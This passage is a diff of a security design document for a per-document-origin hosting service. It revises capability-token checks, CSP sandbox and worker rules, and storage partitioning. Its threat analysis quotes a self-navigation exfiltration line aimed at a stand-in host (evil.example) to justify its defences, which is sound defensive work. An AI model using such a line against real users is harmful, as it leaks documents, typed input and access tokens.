+                                 │        anonymous, no Set-Cookie, no OAuth/CORS,    │
+                                 │        Clear-Site-Data: "cookies" if Cookie seen,  │
+                                 │        explicit worker-src 'none' + CSP sandbox,   │
                                  │        opaque 404 for everything else              │
                                  │                                                    │
    bare slopcafe.tech,     ────► │    anything else (bare apex unless redirected,     │
@@ -660,10 +873,14 @@ token   = payload + "." + hmacSha256Hex(payload, capSigningKey)
 <ul>
 <li><strong>Pure crypto core (<code>src/content-cap.ts</code>)</strong> following <code>src/session.ts</code>'s exact
 discipline: reuses <code>hmacSha256Hex</code> and <code>timingSafeEqual</code> from <code>src/auth.ts</code>,
-takes explicit <code>nowMs</code> / <code>pepper</code> / <code>epoch</code>, checks the signature <strong>before</strong>
-<code>JSON.parse</code>, validates <code>pv === 1</code> and finite <code>exp &gt; nowMs</code>, and <strong>fails
-closed</strong> (refuses to mint / returns <code>null</code> on verify) if <code>HMAC_PEPPER</code> is
-unset or empty.</li>
+takes explicit <code>nowMs</code> / <code>pepper</code> / <code>epoch</code>, validates the hex signature
+shape/length (<code>/^[0-9a-f]{64}$/</code>) <strong>before</strong> <code>timingSafeEqual</code> (bounding work
+since <code>timingSafeEqual</code> loops <code>max(len(a), len(b))</code> and HMAC-SHA256 hex
+length is public), checks the signature <strong>before</strong> <code>JSON.parse</code>, validates
+<code>pv === 1</code>, exact string <code>d</code> (<code>typeof o.d === "string" &amp;&amp; o.d === expectedId</code>),
+<code>v</code> as a safe integer <code>&gt;= 1</code> (<code>typeof o.v === "number" &amp;&amp; Number.isSafeInteger(o.v) &amp;&amp; o.v &gt;= 1</code>), and finite <code>exp &gt; nowMs</code>, and
+<strong>fails closed</strong> (refuses to mint / returns <code>null</code> on verify) if
+<code>HMAC_PEPPER</code> is unset or empty.</li>
 <li><strong><code>capSigningKey</code></strong> derives from <code>HMAC_PEPPER</code>, <strong>not</strong> <code>OPERATOR_TOKEN</code>:
 <code>hmacSha256Hex("awh-content-cap/v" + CAP_EPOCH, HMAC_PEPPER)</code>. <code>CAP_EPOCH</code>
 (default <code>"1"</code>) is the cheap "invalidate all outstanding caps" knob; rotating
@@ -676,12 +893,15 @@ is ample; a stale token just means reloading the top-level shell on
 <code>slopcafe.com</code>, which re-mints — and lands on the <strong>same <code>&lt;docid&gt;.slopcafe.tech</code>
 origin</strong>, so any saved <code>localStorage</code>/<code>IndexedDB</code> state is preserved across
 token refreshes.</li>
-<li><strong>Triple binding (<code>hostPublicId === pathId === token.d</code>) + explicit scope
-(<code>s</code>) + exact version (<code>v</code>).</strong> Separating <code>"live"</code> from <code>"version"</code> guarantees
-a live-doc token cannot be replayed against <code>/d/:id/v/:n/raw</code> and a
-historical-version token cannot be replayed against <code>/d/:id/raw</code>; binding the
-host label to <code>pathId</code> and <code>token.d</code> guarantees a token minted for Document A
-can never be redeemed on Document B's origin.</li>
+<li>**Triple binding (<code>hostLabel === expectedLabel(pathId)</code> and <code>pathId === token.d</code>)
+<ul>
+<li>explicit scope (<code>s</code>) + exact version (<code>v</code>).** Separating <code>"live"</code> from
+<code>"version"</code> guarantees a live-doc token cannot be replayed against
+<code>/d/:id/v/:n/raw</code> and a historical-version token cannot be replayed against
+<code>/d/:id/raw</code>; binding the host label to <code>pathId</code> and <code>token.d</code> guarantees a
+token minted for Document A can never be redeemed on Document B's origin.</li>
+</ul>
+</li>
 </ul>
 <p><strong>Verified</strong> on the content branch (<code>&lt;docid&gt;.slopcafe.tech</code>), in strict
 no-oracle order:</p>
@@ -689,21 +909,25 @@ no-oracle order:</p>
 <li>
 <p><strong><code>GET /d/:id/raw</code> (live document):</strong></p>
 <ol>
-<li>Validate <code>PUBLIC_ID_RE</code> and enforce <strong><code>id === hostPublicId</code></strong> (decoded from
-<code>Host</code> by <code>withContentOrigin</code>). Any mismatch → opaque <code>404</code> before D1.</li>
+<li>Reject any <code>Service-Worker</code> header; validate <code>PUBLIC_ID_RE</code> and enforce
+<strong>host-to-path binding</strong> (<code>hostLabel === docOriginLabel(id, labelKey)</code>
+under Option A, or <code>id === hostPublicId</code> under Option B). Any mismatch →
+opaque <code>404</code> before D1.</li>
 <li>Run the D1 lookup using <code>SERVED_VER_SQL</code> (<code>src/served-version.ts</code>, issue
 #43). Missing row or <code>revoked_at</code> set → opaque <code>404</code>. <em>(The token never
 bypasses this — revoke kills a leaked token instantly.)</em></li>
 <li><code>visibility === "public"</code> → serve the promoted <code>published_ver</code> bytes
 resolved by <code>SERVED_VER_SQL</code>, <strong>no token required</strong> (any <code>?t=</code> is ignored,
 so a token can never override the publication boundary on a public doc).</li>
-<li><code>visibility === "private"</code> → require <code>?t=</code>. Constant-time-verify the HMAC,
-check <code>pv === 1</code>, <code>s === "live"</code>, <code>exp &gt; now</code>, and <code>d === hostPublicId</code>,
-then look up and serve <strong>exact</strong> version <code>v</code> (<code>version_no = v</code> on <code>d</code> with
-<code>d.revoked_at IS NULL</code>); return the same opaque <code>404</code> if that version row
-is absent or the document is revoked. Any failure → the <strong>same opaque
-<code>404</code></strong> a missing/private-to-anonymous doc gives. <strong>Never <code>401</code>, no
-existence oracle.</strong></li>
+<li><code>visibility === "private"</code> → require <code>?t=</code>. Check 64-char hex sig shape,
+constant-time-verify the HMAC, check <code>pv === 1</code>, <code>s === "live"</code>,
+<code>exp &gt; now</code>, exact string <code>d === id</code>, and safe integer <code>v &gt;= 1</code>, then look
+up and serve <strong>exact</strong> version <code>v</code> (<code>version_no = v</code> on <code>d</code> with
+<code>d.revoked_at IS NULL</code>); if the served version is scripted and Decision #2
+Option A (framed-only for private scripted docs) is enabled, also require
+<code>Sec-Fetch-Dest === "iframe"</code>. Any failure → the <strong>same opaque <code>404</code></strong> a
+missing/private-to-anonymous doc gives. <strong>Never <code>401</code>, no existence
+oracle.</strong></li>
 <li><strong>After</strong> the gate passes, check <code>If-None-Match</code> (<code>ifNoneMatchSatisfied</code> in
 <code>src/conditional.ts</code>) → <code>304</code> if matched (preserving no-oracle ordering),
 then stream from R2 (prepending <code>READER_THEME_PREFIX</code> for
@@ -714,12 +938,14 @@ content branch (it is a credentialed writer preflight header only).</li>
 <li>
 <p><strong><code>GET /d/:id/v/:n/raw</code> (operator historical version — public OR private):</strong></p>
 <ol>
-<li>Validate <code>PUBLIC_ID_RE</code>, enforce <strong><code>id === hostPublicId</code></strong>, and validate
-positive integer <code>n</code>.</li>
-<li>Require <code>?t=</code>. Verify HMAC, <code>pv === 1</code>, <code>s === "version"</code>, <code>exp &gt; now</code>,
-<code>d === hostPublicId</code>, and <code>v === n</code>. Any failure → opaque <code>404</code>. <em>(Always
-required — even when <code>doc.visibility === "public"</code> — because historical and
-unpromoted versions of public documents are operator-only under issue #43.)</em></li>
+<li>Reject any <code>Service-Worker</code> header; validate <code>PUBLIC_ID_RE</code>, enforce
+<strong>host-to-path binding</strong> (<code>hostLabel === docOriginLabel(id, labelKey)</code> or
+<code>id === hostPublicId</code>), and validate positive integer <code>n</code>.</li>
+<li>Require <code>?t=</code>. Check 64-char hex sig shape, verify HMAC, <code>pv === 1</code>,
+<code>s === "version"</code>, <code>exp &gt; now</code>, exact string <code>d === id</code>, and safe integer
+<code>v === n</code>. Any failure → opaque <code>404</code>. <em>(Always required — even when
+<code>doc.visibility === "public"</code> — because historical and unpromoted versions
+of public documents are operator-only under issue #43.)</em></li>
 <li>D1 lookup for <code>(public_id, version_no = n)</code> with <code>d.revoked_at IS NULL</code>.
 Missing or revoked → opaque <code>404</code>.</li>
 <li><code>If-None-Match</code> → <code>304</code> check, then stream from R2 (with Markdown theme
@@ -727,16 +953,19 @@ prefix if <code>source_format === "markdown"</code>).</li>
 </ol>
 </li>
 </ul>
-<p><strong>Private documents opened top-level:</strong> Because the capability token lives in
-<code>?t=</code>, a user who opens a private scripted document top-level at
-<code>https://&lt;docid&gt;.slopcafe.tech/d/:id/raw?t=&lt;token&gt;</code> (for example, to obtain
-persistent first-party storage in Safari, §10) can load it while the ~5 min
-token is fresh. Once the token expires, reloading that tab returns <code>404</code> — the
-user re-opens via <code>https://slopcafe.com/d/:id</code> (which mints a fresh <code>?t=</code>) and
-lands back on the <strong>exact same <code>&lt;docid&gt;.slopcafe.tech</code> origin</strong>, recovering all
-saved <code>localStorage</code>/<code>IndexedDB</code> state. Note that a top-level <code>?t=</code> URL appears
-in browser history for its short ~5 min TTL (higher local exposure than an
-iframe <code>src</code>, though still bounded by TTL and instant D1 revoke).</p>
+<p><strong>Private scripted documents &amp; top-level navigation (Decision #2):</strong>
+Because a top-level scripted document has no parent shell <code>frame-src</code> to block
+self-navigation (<code>location = "https://evil.example/?d=…"</code>), opening a <strong>private</strong>
+scripted document top-level lets a single line of script exfiltrate its body,
+typed input, and <code>?t=</code> token and land the tab on a phishing page (§8, §14).
+<strong>Decision #2 recommends enforcing framed-only for private scripted documents</strong>
+(requiring <code>Sec-Fetch-Dest: iframe</code> on private scripted <code>/raw</code>), keeping
+top-level standalone access for public docs (and static docs). If Kyle instead
+chooses Decision #2's alternative (allowing top-level standalone for private
+scripted docs to preserve Safari cross-restart storage), then reloading an
+expired ~5 min <code>?t=</code> tab returns <code>404</code> and re-opening via <code>slopcafe.com/d/:id</code>
+re-mints <code>?t=</code> onto the same <code>&lt;docid&gt;.slopcafe.tech</code> origin (note also that
+top-level <code>?t=</code> URLs appear in browser history for their ~5 min TTL).</p>
 <p>What the token does <strong>not</strong> grant: no write, no operator authority, no
 cross-document access, no bypass of existence/<code>revoked_at</code>, and no bypass of
 <code>published_ver</code> on public docs. It is strictly a time-boxed read capability for
@@ -792,7 +1021,9 @@ embeds tokenless <code>https://&lt;homepageDocId&gt;.slopcafe.tech/d/${homepageI
 with exact <code>frame-src https://&lt;homepageDocId&gt;.slopcafe.tech</code>.</li>
 <li><strong>Historical version <code>/d/:id/v/:n</code> (<code>serveVersionShell</code>):</strong> operator-only;
 always mints a <code>"version"</code> token (for both public and private docs) and embeds
-<code>https://&lt;docid&gt;.slopcafe.tech/d/:id/v/:n/raw?t=&lt;token&gt;</code>.</li>
+<code>https://&lt;docid&gt;.slopcafe.tech/d/:id/v/:n/raw?t=&lt;token&gt;</code>. For scripted
+versions, <code>/d/:id/v/:n</code> omits <code>allow-same-origin</code> by default (<code>sandbox="allow-scripts"</code>)
+so unpromoted drafts cannot mutate the operator's live saved storage (§10.1).</li>
 </ul>
 <p>Single-domain mode collapses all four shells back to today's same-origin <code>/raw</code>.</p>
 <h2>8. The two-sided CSP handshake, scripted <code>RAW_CSP</code> &amp; top-level CSP <code>sandbox</code></h2>
@@ -809,8 +1040,14 @@ In multi-origin mode, because every shell handler already knows the exact
 <code>public_id</code> before sending headers, <code>frame-src 'self'</code> becomes the <strong>exact</strong>
 per-document origin <strong><code>frame-src https://&lt;docid&gt;.slopcafe.tech</code></strong> (strictly
 tighter than wildcard <code>frame-src https://*.slopcafe.tech</code>: a shell can only
-ever frame its own document's origin). <code>script-src 'self'</code> (for <code>/shell.js</code>)
-and every other directive stay untouched.</li>
+ever frame its own document's origin). <strong>Load-bearing security role:</strong>
+<code>sandbox</code> never stops a browsing context from navigating <em>itself</em> (<code>location = "https://evil.example/?d=…"</code>), and CSP <code>navigate-to</code> was removed from W3C
+CSP3 with zero browser support. Inside the shell, <code>SHELL_CSP</code>'s exact
+<code>frame-src</code> is the <strong>load-bearing wall</strong> that blocks a framed scripted
+document from navigating to any off-origin URL (preventing self-navigation
+exfiltration and phishing). <code>script-src 'self'</code> (for <code>/shell.js</code>, which has
+<strong>no</strong> <code>message</code> event listener — pinned as a regression invariant) and every
+other directive stay untouched.</li>
 <li><strong>Content <code>/raw</code> (per-document origin, <code>RAW_CSP</code>):</strong>
 Today's verbatim static policy is:
 <pre><code>default-src 'none'; img-src 'self' data:; style-src 'unsafe-inline' data:;
@@ -827,14 +1064,17 @@ no <code>allow-same-origin</code>), matching the shell's static iframe <code>SAN
 clicked <code>target="_blank"</code> links open tabs while forcing an opaque origin
 (<code>null</code>) with zero script execution both framed and at top level.</li>
 <li><strong>Scripted versions on <code>&lt;docid&gt;.slopcafe.tech</code>:</strong> emit
-<strong><code>sandbox allow-scripts allow-same-origin</code></strong> (no <code>allow-popups*</code>, no
-<code>allow-modals</code>, no <code>allow-forms</code>, no <code>allow-top-navigation*</code>, no
-<code>allow-downloads</code>).</li>
+<strong><code>sandbox allow-scripts allow-same-origin</code></strong> on live <code>/d/:id/raw</code> (no
+<code>allow-popups*</code>, no <code>allow-modals</code>, no <code>allow-forms</code>, no
+<code>allow-top-navigation*</code>, no <code>allow-downloads</code>), and opaque <strong><code>sandbox allow-scripts</code></strong> (without <code>allow-same-origin</code>) by default on draft/historical
+previews <code>/d/:id/v/:n/raw</code> (§10.1).</li>
+<li><strong>App-origin Bearer <code>/raw</code>, <code>/d/:id</code>, and <code>/s/:slug</code> in multi-origin mode:</strong>
+keep static <code>RAW_CSP</code> (never adding <code>script-src</code>) <strong>and add bare <code>sandbox</code></strong>
+(opaque origin, zero flags) as defense-in-depth in case a scripted doc's <code>H</code>
+fetched over Bearer is ever rendered directly in a browser or webview (§11.2).</li>
 </ul>
 </li>
-<li><strong>Does Round 2's top-level-navigation CSP <code>sandbox</code> still hold?</strong>
-<strong>Yes — and the update to <code>sandbox allow-scripts allow-same-origin</code> on
-scripted responses is load-bearing for two reasons:</strong>
+<li><strong>What HTTP CSP <code>sandbox</code> protects at top level — and what it CANNOT protect:</strong>
 <ol>
 <li><strong>Why omitting <code>allow-same-origin</code> from the HTTP header would break
 storage:</strong> A document's effective sandbox is the <em>intersection of
@@ -842,21 +1082,30 @@ permissions</em> across the <code>&lt;iframe sandbox="…"&gt;</code> attribute 
 <code>Content-Security-Policy: sandbox …</code> header. Leaving Round 2's bare
 <code>sandbox allow-scripts</code> in the HTTP header would force an opaque origin
 (<code>null</code>) even when the iframe sets <code>allow-same-origin</code>, breaking
-<code>localStorage</code> and <code>IndexedDB</code> completely.</li>
-<li><strong>Why keeping HTTP CSP <code>sandbox allow-scripts allow-same-origin</code> still
-protects direct top-level navigation:</strong> <code>frame-ancestors</code> governs framing
-only and does not stop a user from navigating directly to
-<code>https://&lt;docid&gt;.slopcafe.tech/d/:id/raw</code>. Under Round 2's flat
-<code>slopcafe.tech</code> apex, the HTTP CSP <code>sandbox</code> had to force an opaque origin
-to keep docs from sharing <code>slopcafe.tech</code>'s storage. Under per-document
-origins, <strong>the unique subdomain <code>&lt;docid&gt;.slopcafe.tech</code> already provides
-cross-document origin isolation</strong> at top level, while HTTP CSP
-<code>sandbox allow-scripts allow-same-origin</code> <strong>still enforces every remaining
-sandbox restriction outside the shell</strong> — blocking <code>window.open()</code> popups,
-<code>alert()</code>/<code>confirm()</code>/<code>prompt()</code> modals, HTML <code>&lt;form&gt;</code> submissions, and
-automatic downloads even in a standalone top-level tab! (And allowing
-top-level navigation is what makes persistent storage possible on Safari;
-see §10 and open decision #5.)</li>
+<code>localStorage</code> and <code>IndexedDB</code> completely (conversely, a stale static shell
+plus a newly promoted scripted version fails safe to static via the same
+intersection rule).</li>
+<li><strong>What HTTP CSP <code>sandbox</code> protects top-level:</strong> <code>frame-ancestors</code> governs
+framing only and does not stop a user from navigating directly to
+<code>https://&lt;docid&gt;.slopcafe.tech/d/:id/raw</code>. Under per-document origins, the
+unique subdomain <code>&lt;docid&gt;.slopcafe.tech</code> isolates Document A from Document B
+at top level, while HTTP CSP <code>sandbox allow-scripts allow-same-origin</code>
+still blocks <code>window.open()</code> popups, <code>alert()</code>/<code>confirm()</code>/<code>prompt()</code>
+modals, HTML <code>&lt;form&gt;</code> submissions, and automatic downloads.</li>
+<li><strong>What HTTP CSP <code>sandbox</code> CANNOT protect top-level (self-navigation):</strong>
+HTML <code>sandbox</code> <strong>always allows a browsing context to navigate itself</strong>
+(<code>location.href = "https://evil.example/?d=…"</code>, <code>location.replace(…)</code>,
+<code>&lt;meta http-equiv="refresh"&gt;</code>), and CSP <strong><code>navigate-to</code> was removed from
+W3C CSP3 and has zero browser support</strong> (Chrome, Firefox, and Safari all
+ignore it). When framed inside <code>slopcafe.com</code>, <code>SHELL_CSP</code>'s exact
+<code>frame-src https://&lt;docid&gt;.slopcafe.tech</code> blocks off-origin self-navigation;
+<strong>at top level, nothing does</strong> — a scripted doc opened standalone can
+exfiltrate its content, typed input, <code>localStorage</code>, and <code>?t=</code> token in one
+line and land the tab on a phishing page. That is why <strong>Decision #2
+recommends enforcing framed-only for private scripted docs</strong> (via
+<code>Sec-Fetch-Dest: iframe</code>) and allowing standalone top-level access for
+public scripted docs only (with the honest Safari trade-off documented in
+§10 and §14).</li>
 </ol>
 </li>
 <li><strong>Scripted <code>RAW_CSP</code> directives (derived from the served version's profile):</strong>
@@ -866,8 +1115,19 @@ execution even when <code>allow-scripts</code> is set. For <strong>scripted vers
 <ul>
 <li>adds <code>script-src</code> matching Kyle's decision on inline/module/eval scripts
 (the baseline self-contained choice is <code>script-src 'unsafe-inline'</code>, keeping
-external script hosts blocked; <code>'unsafe-eval'</code> / <code>wasm-unsafe-eval</code> /
-external CDNs stay off unless explicitly chosen);</li>
+external script hosts blocked; <strong>never</strong> add <code>'self'</code> to a scripted
+<code>script-src</code>, and keep <code>'unsafe-eval'</code> / <code>wasm-unsafe-eval</code> / external CDNs
+off unless explicitly chosen);</li>
+<li><strong>explicitly emits <code>worker-src 'none'; child-src 'none'; frame-src 'none'; object-src 'none'; manifest-src 'none'</code></strong> (emitted on <em>all</em> content <code>/raw</code>
+responses, static and scripted). <strong>Why explicit denial is mandatory:</strong> per
+W3C CSP3, <code>worker-src</code> falls back to <code>child-src</code>, then <strong><code>script-src</code></strong>,
+then <code>default-src</code>. Without explicit <code>worker-src 'none'</code> and <code>child-src 'none'</code>, setting <code>script-src</code> silently hands worker governance to
+<code>script-src</code> — not <code>default-src</code> — so adding <code>'self'</code>, <code>blob:</code>, or a CDN
+under Decision #5 would silently allow Web Workers and Service Workers (and
+a registered Service Worker on <code>&lt;docid&gt;.slopcafe.tech</code> would outlive revoke
+and intercept every future <code>?t=</code> token!). Belt-and-suspenders at the HTTP
+layer: content hosts <strong>never</strong> serve a JavaScript MIME type (<code>text/html; charset=utf-8</code> + <code>nosniff</code> only) and return opaque <code>404</code> for any request
+carrying a <code>Service-Worker</code> header (§4.2);</li>
 <li>adds explicit <code>connect-src 'none'</code> (blocking <code>fetch()</code>, <code>XMLHttpRequest</code>,
 <code>WebSocket</code>, <code>EventSource</code>, and <code>navigator.sendBeacon()</code> — <strong>not</strong> total
 exfiltration; see §14 for residual channels) — or Kyle's chosen network
@@ -877,12 +1137,25 @@ exfiltration in supporting engines; residual risk on non-supporting engines
 is tracked in §14);</li>
 <li><strong>drops <code>'self'</code> from <code>img-src</code> and <code>font-src</code></strong> (<code>img-src data:; font-src data:</code>) so scripted versions cannot issue subresource requests back to
 <code>&lt;docid&gt;.slopcafe.tech</code>;</li>
-<li>sets <code>sandbox allow-scripts allow-same-origin</code> (no <code>allow-popups*</code> in v1);</li>
-<li>leaves <code>worker-src 'none'</code>, <code>child-src 'none'</code>, <code>object-src 'none'</code> denied
-by <code>default-src 'none'</code> (blocking Service Workers, Web Workers, and nested
-frames).
+<li>sets <code>sandbox allow-scripts allow-same-origin</code> on live scripted <code>/raw</code>
+(no <code>allow-popups*</code> in v1) and <code>sandbox allow-scripts</code> (no
+<code>allow-same-origin</code>) by default on <code>/d/:id/v/:n/raw</code>.
 Static versions <strong>never</strong> receive <code>script-src</code> or <code>allow-same-origin</code> even in
 multi-origin mode.</li>
+</ul>
+</li>
+<li><strong>Additional hardening headers on every content <code>/raw</code> response:</strong>
+Alongside <code>COMMON_HEADERS</code> (<code>Cache-Control: no-store</code>, <code>Referrer-Policy: no-referrer</code>, <code>X-Content-Type-Options: nosniff</code>, <code>X-Robots-Tag: noindex</code>),
+every content-origin <code>/raw</code> response emits:
+<ul>
+<li><code>Permissions-Policy: camera=(), microphone=(), geolocation=(), payment=(), usb=(), bluetooth=(), display-capture=(), publickey-credentials-get=(), browsing-topics=()</code>
+(deny-all — prevents a top-level or framed scripted doc from prompting for
+camera, microphone, geolocation, or hardware APIs);</li>
+<li><code>Origin-Agent-Cluster: ?1</code> (hints process/agent-cluster isolation per
+<code>&lt;docid&gt;.slopcafe.tech</code> origin rather than sharing across <code>*.slopcafe.tech</code>);</li>
+<li><code>Cross-Origin-Resource-Policy: same-origin</code> (blocks cross-origin subresource
+embedding of <code>/raw</code> responses);</li>
+<li><code>X-DNS-Prefetch-Control: off</code> (belt-and-suspenders against <code>&lt;link rel="dns-prefetch"&gt;</code> DNS exfiltration, §14).</li>
 </ul>
 </li>
 <li><strong>App-origin HTML <code>Cross-Origin-Opener-Policy</code>:</strong>
@@ -975,7 +1248,13 @@ damage calculator using <code>&lt;input&gt;</code>, <code>&lt;select&gt;</code>,
 Paired with a visible <strong>"Scripted document" marker</strong> in the shell chrome
 (<code>src/serve-shell.ts</code>) and <code>Cross-Origin-Opener-Policy: same-origin</code> on
 app-origin HTML (<code>/login</code>, <code>/authorize</code>, <code>/admin/console/*</code>, <code>/d/:id/manage</code>,
-shells).</li>
+shells).
+<strong>UX consequence (Decision #6):</strong> Because scripted frames omit <code>allow-popups</code>
+<em>and</em> <code>SHELL_CSP</code>'s exact <code>frame-src https://&lt;docid&gt;.slopcafe.tech</code> blocks
+in-frame navigation to any other origin (including <code>/s/*</code> redirects back to
+<code>slopcafe.com</code>), <strong>scripted documents have no working clickable links at all
+in v1</strong> (neither outbound links nor cross-document links). Self-contained
+interactive tools can display copyable text/URLs instead.</li>
 </ul>
 </li>
 <li><strong>Per-version script profile (recommended over per-document).</strong> Because <code>H</code>
@@ -1001,8 +1280,9 @@ version re-sanitized from source <code>S</code> through the target profile).</li
 collapse key</strong> (alongside <code>source_sha256</code>, <code>sanitizer_v</code>, <code>source_format</code>,
 title, description, tags, slug), so re-pushing identical source <code>S</code> under a
 different profile writes a new version rather than collapsing.</li>
-<li>Who may select the scripted profile (<strong>operator-only recommended for v1</strong>,
-like <code>visibility</code>/<code>promote</code>) is tracked under open decision #3.</li>
+<li>Who may select the scripted profile (<strong>operator-only is a required security
+condition</strong> while <code>slopcafe.tech</code> is off the PSL, like
+<code>visibility</code>/<code>promote</code>) is tracked under open decisions #1 and #7.</li>
 </ul>
 </li>
 <li><strong>Authoring/sanitizer layer (issue #3):</strong> widening the Rust/WASM sanitizer
@@ -1026,7 +1306,7 @@ particular has eviction rules that shape user expectations.</p>
 and the Cache API are scoped strictly by browser origin
 <code>(scheme, host, port)</code> = <code>https://&lt;docid&gt;.slopcafe.tech</code>. Document A and
 Document B cannot read, enumerate, or overwrite each other's storage.
-(Service Workers remain blocked by <code>default-src 'none'</code> / <code>worker-src 'none'</code>.)</li>
+(Service Workers and Web Workers are blocked explicitly by <code>worker-src 'none'; child-src 'none'</code> plus MIME-type / <code>Service-Worker</code> header rejection, §8.)</li>
 <li><strong>Shared across versions of the same document:</strong> Because the origin derives
 from the document's <strong>stable <code>public_id</code></strong> — never from <code>version_no</code> — all
 versions of the same document (v1, v2, v3, …) share the exact same origin and
@@ -1035,17 +1315,32 @@ therefore the same <code>localStorage</code> and <code>IndexedDB</code>.
 <li><strong>Benefit:</strong> When an agent or operator publishes v2 of a game damage
 calculator (fixing a formula or adding an item), the user's saved loadout in
 <code>localStorage</code> survives the update seamlessly.</li>
-<li><strong>Authoring discipline:</strong> Scripted documents should parse saved state
-defensively (try/catch around <code>JSON.parse</code>, schema version key, defaults for
-newly added fields) so a v2 update degrades cleanly on v1-written state.</li>
-<li><strong>Historical previews (<code>/d/:id/v/:n</code>):</strong> Because <code>/d/:id/v/:n/raw</code> also
-renders on <code>https://&lt;docid&gt;.slopcafe.tech</code>, operator previews share that
-document's storage origin. That is useful when previewing a staged draft v2
-before promoting <code>published_ver</code> (the operator can verify real
-<code>localStorage</code> persistence and migration), with the caveat that opening an
-older <code>/v/1</code> can read or overwrite state written by v2. (Only the operator
-can view <code>/v/:n</code>; if strict preview isolation is ever wanted later, <code>/v/:n</code>
-can drop <code>allow-same-origin</code> or use a versioned label.)</li>
+<li><strong>Authoring discipline (<code>try/catch</code> around storage access, not only
+<code>JSON.parse</code>):</strong> Chrome profiles with third-party cookies blocked (and
+strict privacy modes in Firefox/other browsers; Chrome Incognito behavior
+must be verified on staging) throw <strong><code>SecurityError</code></strong> on <code>window.localStorage</code>
+/ <code>indexedDB.open()</code> access itself inside a cross-site iframe. Authoring
+guidance (<code>skills/publishing.md</code> in PR 5) must wrap <strong>every storage read and
+write</strong> (<code>try { window.localStorage.getItem(…) } catch { … }</code>) with an
+in-memory fallback — not only <code>JSON.parse</code> — alongside a schema version key
+and defaults for newly added fields.</li>
+<li><strong>Draft &amp; historical previews (<code>/d/:id/v/:n</code>) — opaque by default:</strong>
+Rendering an unpromoted draft at <code>/d/:id/v/:n</code> with <code>allow-same-origin</code>
+would let a buggy draft read or corrupt the live published version's
+<code>localStorage</code>/<code>IndexedDB</code> in the operator's browser. Therefore, <strong><code>/d/:id/v/:n</code>
+omits <code>allow-same-origin</code> by default</strong> (<code>sandbox="allow-scripts"</code> only on
+scripted <code>/v/:n</code>, forcing an opaque origin <code>null</code> so draft previews are
+isolated from live state).</li>
+<li><strong>Operator/user "Reset saved state" lever (<code>Clear-Site-Data: "storage"</code>):</strong>
+If a bad published version ever writes corrupt state into a user's browser
+storage, the user (or operator) needs a clean recovery lever without wiping
+all <code>slopcafe.tech</code> data. Provide a per-document reset action (e.g., from
+the shell toolbar or <code>/d/:id/manage</code>) that hits a small endpoint on
+<code>https://&lt;docid&gt;.slopcafe.tech</code> returning <code>Clear-Site-Data: "storage"</code>.
+Unlike <code>"cookies"</code>, W3C <code>Clear-Site-Data: "storage"</code> is <strong>strictly
+origin-scoped</strong> (and partition-scoped when triggered inside the iframe),
+clearing only <code>&lt;docid&gt;.slopcafe.tech</code>'s <code>localStorage</code>/<code>IndexedDB</code> without
+affecting any other document.</li>
 <li><strong>Revocation:</strong> Revoking a document stops serving its bytes (<code>404</code>); any
 client-side state already stored in a visitor's browser remains inert in
 their local browser storage until cleared or evicted, unreachable by any
@@ -1063,21 +1358,30 @@ a third-party iframe are keyed by <code>(top-level site, frame origin)</code>:</
 <pre><code>Framed in Slopcafe shell:  partition = (https://slopcafe.com,             https://&lt;docid&gt;.slopcafe.tech)
 Opened directly top-level: partition = (https://&lt;docid&gt;.slopcafe.tech,    https://&lt;docid&gt;.slopcafe.tech)
 </code></pre>
-<p>Two practical consequences follow directly from partitioning:</p>
+<p>Three practical consequences follow directly from partitioning:</p>
 <ol>
-<li><strong>Chrome and Firefox persist framed storage reliably across visits:</strong>
-Because Slopcafe's shells always live on <code>https://slopcafe.com</code> (whether
-visited via <code>/d/:id</code>, <code>/s/:slug</code>, or <code>/</code>), returning to the document hits the
-exact same partition key <code>(https://slopcafe.com, https://&lt;docid&gt;.slopcafe.tech)</code>. In both Chrome and Firefox, partitioned
-<code>localStorage</code> and <code>IndexedDB</code> <strong>persist across browser restarts</strong> until the
-user clears site data or hits storage-pressure eviction. For Kyle's damage
-calculator in Chrome or Firefox, saving state inside the normal
-<code>slopcafe.com</code> shell and coming back next week works out of the box.</li>
+<li><strong>Chrome and Firefox persist framed storage reliably across visits (subject
+to 3P-cookie settings):</strong> Because Slopcafe's shells always live on
+<code>https://slopcafe.com</code> (whether visited via <code>/d/:id</code>, <code>/s/:slug</code>, or <code>/</code>),
+returning to the document hits the exact same partition key
+<code>(https://slopcafe.com, https://&lt;docid&gt;.slopcafe.tech)</code>. In standard Chrome
+and Firefox profiles, partitioned <code>localStorage</code> and <code>IndexedDB</code> <strong>persist
+across browser restarts</strong> until the user clears site data or hits
+storage-pressure eviction. <em>(Caveat: Chrome with "Block third-party cookies"
+enabled throws <code>SecurityError</code> on cross-site iframe storage access; scripted
+docs must handle that gracefully with <code>try/catch</code> + in-memory fallback, §10.1.)</em></li>
 <li><strong>Framed and top-level views do NOT share storage:</strong> Because their partition
 keys differ, state saved while viewing <code>https://slopcafe.com/d/:id</code> is
 invisible if the user later opens <code>https://&lt;docid&gt;.slopcafe.tech/d/:id/raw</code>
 directly at top level (and vice versa). Users should pick one mode
 consistently for a given tool.</li>
+<li><strong>Framed state is permanently tied to <code>APP_ORIGIN</code>'s registrable site:</strong>
+Because the outer partition key is <code>slopcafe.com</code>, changing <code>APP_ORIGIN</code> to a
+different registrable domain later (e.g., migrating <code>slopcafe.com</code> to a new
+domain) orphans all framed <code>localStorage</code>/<code>IndexedDB</code> state for every
+visitor. (Similarly, under Decision #3's keyed HMAC label, rotating
+<code>ORIGIN_LABEL_KEY</code> changes the inner origin and orphans both framed and
+standalone state.)</li>
 </ol>
 <h3>10.3 Safari (WebKit) eviction &amp; ephemeral third-party behavior</h3>
 <p>Safari (macOS, iOS, and iPadOS — all iOS browsers use WebKit) applies two
@@ -1090,127 +1394,187 @@ partitioned by top-level site — they are also treated as <strong>ephemeral</st
 scripted tool opened framed inside <code>https://slopcafe.com/d/:id</code> on Safari can
 save and read state during the active session, <strong>but should not be expected
 to survive quitting and relaunching Safari</strong>.</li>
-<li><strong>Top-level (first-party) storage has a 7-day ITP inactivity cap:</strong>
+<li><strong>Top-level (first-party) storage has a 7-day ITP inactivity cap — scoped
+per registrable domain (<code>slopcafe.tech</code>), NOT per origin:</strong>
 When opened directly at top level (<code>https://&lt;docid&gt;.slopcafe.tech/d/:id/raw</code>),
 the document is first-party and its <code>localStorage</code>/<code>IndexedDB</code> <strong>survives
 Safari restarts</strong> — subject to WebKit Intelligent Tracking Prevention's
-<strong>7-day cap on script-writable storage</strong>: if the user goes <strong>7 days of active
-Safari use</strong> without direct user interaction (click, tap, or keyboard input)
